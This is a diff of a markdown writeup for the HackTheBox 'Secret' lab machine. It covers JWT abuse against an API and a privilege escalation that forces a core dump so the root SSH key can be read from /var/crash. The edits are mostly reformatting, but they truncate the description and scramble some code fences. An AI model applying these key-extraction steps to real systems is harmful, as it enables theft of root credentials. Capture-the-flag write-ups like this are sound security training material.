@@ -1,21 +1,9 @@
 ---
 description: >-
-  Secret HackTheBox Easy Linux machine writeup covering Code Analysis, Abusing an API, Json
-  Web Tokens (JWT), Abusing/Leveraging Core Dump (Privilege Escalation), with practical
-  enumeration, exploitation, foothold, and privilege escalation notes.
+  Secret HackTheBox Easy Linux machine writeup covering Code Analysis, Abusing
+  an API, Json Web Tokens (JWT), Abusing/Leveraging Core Dump (Privilege
+  Escalation), with practical enumeration, exploitatio
 icon: linux
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - linux
-  - easy
-  - secret
-  - code-analysis
-  - abusing-an-api
-  - json-web-tokens-jwt
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -34,9 +22,22 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - secret
+  - code-analysis
+  - abusing-an-api
+  - json-web-tokens-jwt
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Secret HackTheBox Writeup
+
 {% embed url="https://app.hackthebox.com/machines/408" %}
 
 {% hint style="warning" %}
@@ -151,7 +152,7 @@ This returns us an authentication token (`auth-token`).
 
 <figure><img src="../../../.gitbook/assets/image (1241).png" alt=""><figcaption></figcaption></figure>
 
-### Vulnerability check [JSON Web Token](../../../web-vulnerabilities/json-web-token-jwt-attack)
+### Vulnerability check [JSON Web Token](../../../web-vulnerabilities/json-web-token-jwt-attack/)
 
 Use a site to decode the JWT to read and manipulate its contents.
 
@@ -304,8 +305,7 @@ curl -s -X GET -G "http://secret.htb:3000/api/logs" -H "auth-token: eyJhbGciOiJI
 
 <figure><img src="../../../.gitbook/assets/image (2317).png" alt=""><figcaption></figcaption></figure>
 
-**Terminal Handling:**/
-Once you have access to the Linux server, here are the commands to run for efficient processing in the terminal:
+**Terminal Handling:**/ Once you have access to the Linux server, here are the commands to run for efficient processing in the terminal:
 
 ```bash
 script /dev/null -c bash
@@ -350,36 +350,47 @@ Errors are saved in the `/var/crash` directory. Here's how to create a core dump
     Enter source file/directory name: /root/.ssh/id_rsa
     ```
 
-_(SSH root key)_
-2.  **Save results to a file?**
+_(SSH root key)_ 2. **Save results to a file?**
 
-    ```css
-    Save results to a file? [y/N]: ^Z
-    ```
+````
+```css
+Save results to a file? [y/N]: ^Z
+```
+````
 
-_(Put to background)_
-3.  **Get the PID:**
+_(Put to background)_ 3. **Get the PID:**
 
-    ```bash
-    ps
-    ```
+````
+```bash
+ps
+```
 
-    _(Copier le PID)_
-4.  **Tuer le processus :**
+_(Copier le PID)_
+````
 
-    ```bash
-    kill -BUS 'PID'
-    ```
-5.  **Rerun the binary:**
+4\. **Tuer le processus :**
 
-    ```bash
-    fg
-    ```
-6.  **Check core dumps directory:**
+````
+```bash
+kill -BUS 'PID'
+```
+````
 
-    ```bash
-    ls -l /var/crash
-    ```
+5\. **Rerun the binary:**
+
+````
+```bash
+fg
+```
+````
+
+6\. **Check core dumps directory:**
+
+````
+```bash
+ls -l /var/crash
+```
+````
 
 _(A new file appears: `_opt_count.1000.crash`)_
 
